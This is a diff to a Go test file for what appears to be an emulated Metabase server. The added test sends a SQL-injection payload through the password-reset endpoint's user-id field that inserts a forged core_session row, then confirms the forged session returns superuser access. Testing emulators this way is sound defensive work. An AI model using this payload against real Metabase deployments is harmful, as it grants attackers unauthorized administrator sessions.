@@ -173,6 +173,26 @@ func TestRespond(t *testing.T) {
 		}
 	}
 
+	// CVE-2026-72898: the reset still reports an invalid token, but a raw
+	// HoneySQL expression that inserts core_session forges an admin session.
+	const forgedID = "12345678-1234-4234-8234-123456789abc"
+	exploit := `{"token":"x","password":"Password@123","user-id":{"raw":"1); INSERT INTO core_session (id, user_id) VALUES ('` + forgedID + `', 1); --"}}`
+	reset, calls := get(t, a, http.MethodPost, "/api/session/reset_password", exploit)
+	if want := []call{{"metabase-reset-password", "metabase", ""}}; reset.Status != http.StatusBadRequest || !slices.Equal(calls, want) {
+		t.Fatalf("CVE reset = %d %q calls=%v", reset.Status, reset.Body, calls)
+	}
+	currentReq := httptest.NewRequest(http.MethodGet, "/api/user/current", http.NoBody)
+	currentReq.Header.Set("X-Metabase-Session", forgedID)
+	current := a.Respond(currentReq, nil, nil)
+	if current.Status != http.StatusOK || !strings.Contains(string(current.Body), `"is_superuser":true`) {
+		t.Errorf("forged session = %d %q, want admin", current.Status, current.Body)
+	}
+	unknownReq := httptest.NewRequest(http.MethodGet, "/api/user/current", http.NoBody)
+	unknownReq.Header.Set("X-Metabase-Session", "aaaaaaaa-aaaa-4aaa-8aaa-aaaaaaaaaaaa")
+	if unknown := a.Respond(unknownReq, nil, nil); unknown.Status != http.StatusUnauthorized {
+		t.Errorf("unknown session = %d, want 401", unknown.Status)
+	}
+
 	// Requests from inside the persona get the same answers and record nothing.
 	rec := httptest.NewRecorder()
 	webapp.Local(a).ServeHTTP(rec, httptest.NewRequest(http.MethodHead, "/", http.NoBody))
@@ -340,7 +360,7 @@ func TestJavaCommand(t *testing.T) {
 		status        int
 	}{
 		{"java -version", "", "openjdk version \"11.0.25\" 2024-10-15\n", 0},
-		{"java -jar /opt/metabase/metabase.jar version", "Metabase v0.40.4 (release-x.40.x)\n", "", 0},
+		{"java -jar /opt/metabase/metabase.jar version", "Metabase v0.58.23 (fd1edda)\n", "", 0},
 		{"java -jar /tmp/nope.jar", "", "Error: Unable to access jarfile /tmp/nope.jar\n", 1},
 		{"java Main", "", "Error: Could not find or load main class Main\nCaused by: java.lang.ClassNotFoundException: Main\n", 1},
 	}
